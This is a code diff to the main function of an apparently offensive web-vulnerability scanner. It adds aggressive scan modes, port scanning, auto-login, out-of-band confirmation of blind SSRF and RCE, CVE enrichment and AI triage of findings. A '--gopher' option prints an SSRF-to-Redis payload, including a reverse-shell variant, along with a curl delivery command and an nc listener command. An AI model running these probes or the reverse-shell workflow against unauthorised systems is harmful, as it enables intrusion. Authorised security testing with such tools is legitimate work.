+                    help="Login page/endpoint for auto-login (default: the scanned base URL)")
+    ap.add_argument("--login-api",            default="", dest="login_api",
+                    help="Explicit login POST endpoint if it differs from the login page")
+    ap.add_argument("--login-browser",        action="store_true", dest="login_browser",
+                    help="Drive a real headless browser for auto-login (needed for SPA/JS logins; needs Playwright)")
+    ap.add_argument("--auth-check-url",       default="", dest="auth_check_url",
+                    help="Authenticated endpoint used to VERIFY a captured session (default: /api/me, /api/account …)")
     ap.add_argument("--tools",                action="store_true",
                     help="Audit installed offensive CLIs + print target-wired one-liners")
     ap.add_argument("--redteam",              action="store_true",
                     help="Red-team bundle: --full + --manual + all bypass modules + TLS-downgrade")
-    ap.add_argument("--full",                 action="store_true", help="Enable ALL optional modules")
+    ap.add_argument("--full",                 action="store_true", help="Enable ALL optional modules (passive + active modules, but NOT --active OOB probes / all-hosts / cvemap)")
+    ap.add_argument("--everything", "--all",   action="store_true", dest="everything",
+                    help="THE one-command maximal run: aggressive (= --full + --active) + --all-hosts + "
+                         "--ports top1000 + --cvemap + --cve-feed + HTML/JSON/SARIF. Authorised targets only.")
     # ── v4.0: profiles, concurrency, safety gate, output ──────────────────────
     ap.add_argument("--profile",              choices=["passive","safe","aggressive"], default=None,
                     help="passive=read-only recon; safe=+non-destructive probes; aggressive=+injection/active (implies --active)")
@@ -5057,6 +7004,9 @@ def main():
     ap.add_argument("--ai-provider",          default="auto", choices=["auto","ollama","groq","anthropic"],
                     help="AI provider for triage/plan (default auto)")
     ap.add_argument("--ai-model",             default="", help="Override AI model name")
+    ap.add_argument("--no-ai-verify",         action="store_true", dest="no_ai_verify",
+                    help="Disable the cross-model adversarial verification of CONFIRMED High/Critical "
+                         "findings (by default a DIFFERENT model re-judges them to kill false positives)")
     ap.add_argument("--ai-min-sev",           default="Medium", dest="ai_min_sev",
                     choices=["Critical","High","Medium","Low","Info"],
                     help="Only AI-triage findings at or above this severity (default Medium)")
@@ -5074,6 +7024,37 @@ def main():
     ap.add_argument("--min-confidence",       type=float, default=0.8, dest="min_confidence")
     args = ap.parse_args()
 
+    # ── --gopher: generate an SSRF→backend payload and exit (no scan) ─────────
+    if args.gopher:
+        res = make_gopher_payload(args.gopher, host=args.gopher_host, port=args.gopher_port,
+                                  rhost=args.gopher_rhost, rport=args.gopher_rport, cmd=args.gopher_cmd)
+        if isinstance(res, dict):
+            print(res.get("note") or res.get("error") or res)
+            return 0 if res.get("note") else 2
+        print(f"# gopher {args.gopher} payload (edit host/ATTACKER as needed):")
+        print(res)
+        if args.gopher in ("redis", "redis-rev"):
+            print("\n# Deliver via the SSRF sink, e.g.:  curl 'https://TARGET/?url=" + res + "'")
+            print("# Then (redis-rev) start a listener:  nc -lvnp " + str(args.gopher_rport))
+        return 0
+
+    if not args.target:
+        ap.error("the following argument is required: -t/--target (unless --gopher is used)")
+
+    # ── --everything / --all: the single maximal command (cascades below) ─────
+    if getattr(args, "everything", False):
+        args.profile = "aggressive"          # → --full + --active (intrusive probes on)
+        args.all_hosts = True                # every live subdomain
+        args.cvemap = True                   # external CVE-DB enrichment
+        args.html = args.json = args.sarif = True
+        if not args.ports:
+            args.ports = "top1000"
+        if not args.oob and not args.ssrf_callback and args.no_oob_auto:
+            console.print("[yellow]--everything runs --active blind probes but --no-oob-auto is set. For OOB "
+                          "confirmation, drop --no-oob-auto (auto interactsh) or add --ssrf-callback.[/yellow]"
+                          if HAS_RICH else
+                          "NOTE: --no-oob-auto set; blind SSRF/RCE will stay UNCONFIRMED.")
+
     # ── Scan profiles: convenience bundles of module flags + safety gate ──────
     if args.profile == "passive":
         # Read-only recon only: no injection, no active probes.
@@ -5084,6 +7065,8 @@ def main():
                   "open_redirect","idor","lfi_xxe","race","cache_poison","nuclei",
                   "access_bypass","tls_downgrade","xss"]:
             setattr(args, m, True)
+        if not args.ports:
+            args.ports = "top100"
     elif args.profile == "aggressive":
         args.full = True
         args.active = True
@@ -5094,6 +7077,9 @@ def main():
         args.manual = args.tools = args.deep = args.content = True
         args.access_bypass = args.tls_downgrade = True
         args.all_hosts = True
+        if not args.ports:
+            args.ports = "top1000"
+        args.cvemap = True
 
     # --full enables every module
     if args.full:
@@ -5103,6 +7089,9 @@ def main():
         args.cve = args.idn = args.cache_poison = args.lib_versions = True
         args.access_bypass = args.tls_downgrade = args.xss = True
         args.manual = args.tools = args.deep = args.cve_feed = args.content = True
+        args.auto_manual = True
+        if not args.ports:
+            args.ports = "top100"
 
     # --deep needs the discovery modules to have something to test
     if args.deep:
@@ -5110,6 +7099,27 @@ def main():
     # OOB host defaults to the SSRF callback
     if not args.oob and args.ssrf_callback:
         args.oob = args.ssrf_callback
+
+    # ── Managed OOB session ───────────────────────────────────────────────────
+    # When active probing is on and the user gave NO explicit callback, spawn a
+    # managed interactsh session so blind SSRF/RCE probes self-confirm instead of
+    # emitting "watch your listener" noise. Falls back silently if the client is
+    # absent or the OOB servers are unreachable (then static --ssrf-callback, if
+    # any, still works).
+    if args.active and not args.oob and not args.no_oob_auto:
+        if tool_path("interactsh-client"):
+            _sess = OOBSession()
+            console.print("  → spawning managed interactsh session for OOB auto-confirmation …")
+            if _sess.start():
+                OOB_SESSION = _sess
+                args.oob = _sess.domain
+                console.print(f"  ✓ managed OOB domain: [cyan]{_sess.domain}[/cyan]"
+                              if HAS_RICH else f"  managed OOB domain: {_sess.domain}")
+            else:
+                console.print("  ⚠ managed interactsh failed to start — OOB auto-confirm disabled")
+        else:
+            console.print("  ⚠ interactsh-client not found — OOB auto-confirm disabled "
+                          "(install it or pass --ssrf-callback)")
 
     # Configure the shared HTTP layer (connection pool, rate limit, retries, gate).
     # Unauthenticated by design: no cookies/session/auth headers are ever sent.
@@ -5204,6 +7214,27 @@ def main():
     cov_hosts = scan_urls[:_host_cap]
     console.print(f"  → per-host modules will cover {len(cov_hosts)} host(s)"
                   if HAS_RICH else f"  covering {len(cov_hosts)} host(s)")
+
+    # 3b. Port scan (in-process TCP connect) — feeds banners into tech/CVE
+    if getattr(args, "ports", ""):
+        console.print(f"\n[bold]3b. Port Scan ({args.ports})[/bold]" if HAS_RICH else f"\n3b. Port Scan ({args.ports})")
+        seen_ps_hosts = set()
+        for url in cov_hosts:
+            ph = re.sub(r'^https?://', '', url).split('/')[0].split(':')[0]
+            if ph in seen_ps_hosts:
+                continue
+            seen_ps_hosts.add(ph)
+            pf = scan_ports(ph, spec=args.ports)
+            for f in pf:
+                all_findings.append(f)
+                # surface interesting service banners to the tech fingerprint
+                if f.get("banner"):
+                    result.technologies.setdefault(ph, [])
+                    tag = f"{f['service']}: {f['banner'][:40]}"
+                    if tag not in result.technologies[ph]:
+                        result.technologies[ph].append(tag)
+            openc = len(pf)
+            console.print(f"  {ph}: {openc} open port(s)")
 
     # 4. WAF fingerprinting
     if args.waf:
@@ -5465,6 +7496,19 @@ def main():
             for xf in detect_reflected_xss(u): all_findings.append(xf)
             for sf in detect_ssti(u):          all_findings.append(sf)
 
+    # 19c. AUTO-MANUAL — run the by-hand playbook across the full surface.
+    #      Placed before the OOB poll (below) so blind probes it mints get
+    #      promoted-or-dropped with the rest. Runs last among the recon modules so
+    #      result.endpoints / result.parameters are already populated.
+    if getattr(args, "auto_manual", False):
+        console.print("\n[bold]19c. Auto-Manual Playbook[/bold]" if HAS_RICH else "\n19c. Auto-Manual Playbook")
+        # Turn --creds-a/--creds-b into verified sessions (auto-login) before probing,
+        # so the user never has to paste a token. Raw --auth-a/-b still take priority.
+        if getattr(args, "creds_a", "") or getattr(args, "creds_b", ""):
+            resolve_auto_auth(args, base_url)
+        for mf in run_auto_manual(result, scan_urls, base_url, domain, args):
+            all_findings.append(mf)
+
     # 20. S3
     if args.s3:
         console.print("\n[bold]20. Cloud Storage Check[/bold]" if HAS_RICH else "\n20. Cloud Storage")
@@ -5494,11 +7538,16 @@ def main():
                 if "error" in n: all_passed.append(f"nuclei: {n['error']}")
                 else: all_findings.append(n)
 
-    # 23. CVE fingerprints
+    # 23. CVE fingerprints (version-verified; CISA KEV cross-checked)
     if args.cve:
-        console.print("\n[bold]23. CVE Fingerprints[/bold]" if HAS_RICH else "\n23. CVE")
+        console.print("\n[bold]23. CVE Fingerprints (version-verified)[/bold]" if HAS_RICH else "\n23. CVE")
+        kev_ids = set()
+        if not getattr(args, "no_kev", False):
+            kev_ids = fetch_kev_catalog(out_dir)
+            if kev_ids:
+                console.print(f"  CISA KEV catalogue loaded: {len(kev_ids)} actively-exploited CVE ids")
         for url in cov_hosts:
-            for cf in check_cve_fingerprints(url): all_findings.append(cf)
+            for cf in check_cve_fingerprints(url, kev_ids=kev_ids): all_findings.append(cf)
 
     # 23b. Live NVD CVE feed — fresh CVEs matched to detected technologies
     if getattr(args, "cve_feed", False):
@@ -5506,6 +7555,23 @@ def main():
         feed = run_cve_feed(result)
         console.print(f"  {len(feed)} fresh CVE lead(s) from NVD for detected tech")
         for cf in feed: all_findings.append(cf)
+
+    # 23c. cvemap enrichment (optional external CLI, keyed to detected tech)
+    if getattr(args, "cvemap", False):
+        console.print("\n[bold]23c. cvemap enrichment[/bold]" if HAS_RICH else "\n23c. cvemap")
+        kws = set()
+        for techs in (result.technologies or {}).values():
+            for t in techs:
+                tok = re.split(r"[\s/:]+", str(t))[0].strip().lower()
+                if tok and len(tok) >= 3:
+                    kws.add(tok)
+        cm = run_cvemap(kws)
+        errs = [x for x in cm if x.get("error")]
+        if errs:
+            console.print(f"  {errs[0]['error']}")
+        else:
+            console.print(f"  {len(cm)} cvemap CVE lead(s) for detected tech")
+            for cf in cm: all_findings.append(cf)
 
     # 24. Import Dalfox
     if args.import_dalfox:
@@ -5522,6 +7588,42 @@ def main():
             nf = parse_nuclei_jsonl(p.read_text(encoding="utf-8",errors="replace"))
             all_findings.extend(nf)
             console.print(f"  Imported {len(nf)} nuclei finding(s)")
+
+    # ── Managed OOB correlation ───────────────────────────────────────────────
+    # Poll the interactsh stream: promote every probe whose marker received an
+    # interaction to a CONFIRMED finding bound to its exact URL+param, and drop
+    # the probes that never fired (we watched — nothing came — so it is not a bug).
+    if OOB_SESSION is not None:
+        console.print("\n  → polling managed interactsh for OOB confirmations …")
+        hits = OOB_SESSION.poll_hits()
+        kept, confirmed, dropped = [], 0, 0
+        for f in all_findings:
+            mk = f.get("_oob_marker")
+            if not mk:
+                kept.append(f); continue
+            if mk in hits:
+                info = hits[mk]
+                cls  = f.get("_oob_class", "SSRF")
+                cl   = cls.lower()
+                # RCE-class (cmdi / Log4Shell / blind SSTI) = Critical; SSRF/XXE = High.
+                crit = any(t in cl for t in ("command injection", "rce", "jndi", "log4shell", "ssti"))
+                f["severity"] = "Critical" if crit else "High"
+                f["category"] = "rce" if crit else f.get("category", "ssrf")
+                f["title"]    = f"CONFIRMED blind {cls} — OOB callback fired ({info['protocol']})"
+                f["detail"]   = ("Out-of-band interaction received by the managed interactsh listener for "
+                                 f"this exact injection. Protocol: {info['protocol']}; source address: "
+                                 f"{info['remote'] or 'n/a'}. The target performed a server-side request to "
+                                 "our callback driven by this parameter — the blind probe is proven, not a lead.")
+                for k in ("_oob_marker", "_oob_class"):
+                    f.pop(k, None)
+                kept.append(f); confirmed += 1
+            else:
+                dropped += 1
+        all_findings = kept
+        OOB_SESSION.stop()
+        OOB_SESSION = None
+        msg = f"  OOB correlation: {confirmed} CONFIRMED, {dropped} unconfirmed probe(s) dropped"
+        console.print(f"  [green]{msg}[/green]" if HAS_RICH and confirmed else msg)
 
     # Finalise
     all_findings = dedup_findings(all_findings)
@@ -5567,11 +7669,24 @@ def main():
         else:
             if args.ai_triage:
                 console.rule(f"[bold magenta]AI TRIAGE ({provider}/{model})") if HAS_RICH else print(f"\n=== AI TRIAGE ({provider}/{model})")
-                result.ai_triage = run_ai_triage(all_findings, provider, model, args.ai_min_sev)
+                vp, vm = ("", "") if args.no_ai_verify else ai_second_opinion(provider, model)
+                if vp:
+                    console.print(f"  [dim]cross-model verify: {vp}/{vm}[/dim]" if HAS_RICH
+                                  else f"  cross-model verify: {vp}/{vm}")
+                elif not args.no_ai_verify:
+                    console.print("  [dim]cross-model verify: skipped (no second model available)[/dim]"
+                                  if HAS_RICH else "  cross-model verify: skipped (no second model available)")
+                result.ai_triage = run_ai_triage(all_findings, provider, model, args.ai_min_sev, vp, vm)
                 confirmed = [t for t in result.ai_triage if t.get("decision") == "CONFIRMED"]
-                console.print(f"  ✅ Confirmed: {len(confirmed)} | ❌ Rejected: "
+                verified = [t for t in confirmed if t.get("verify_verdict") == "UPHELD"]
+                disputed = [t for t in result.ai_triage if t.get("decision") == "DISPUTED"]
+                console.print(f"  ✅ Confirmed: {len(confirmed)}"
+                              + (f" ([bold green]{len(verified)} cross-model verified[/bold green])" if vp and HAS_RICH
+                                 else f" ({len(verified)} cross-model verified)" if vp else "")
+                              + f" | ❌ Rejected: "
                               f"{sum(1 for t in result.ai_triage if t.get('decision')=='REJECTED')} | "
-                              f"⚠ Likely-FP: {sum(1 for t in result.ai_triage if t.get('decision')=='LIKELY_FP')}")
+                              f"⚠ Likely-FP: {sum(1 for t in result.ai_triage if t.get('decision')=='LIKELY_FP')}"
+                              + (f" | 🔴 Disputed: {len(disputed)}" if disputed else ""))
                 for t in sorted(confirmed, key=lambda x: -x.get("cvss",0))[:5]:
                     console.print(f"    🎯 CVSS {t.get('cvss',0):.1f} — {t.get('report_title') or t.get('title','')[:60]}")
             if args.ai_plan:
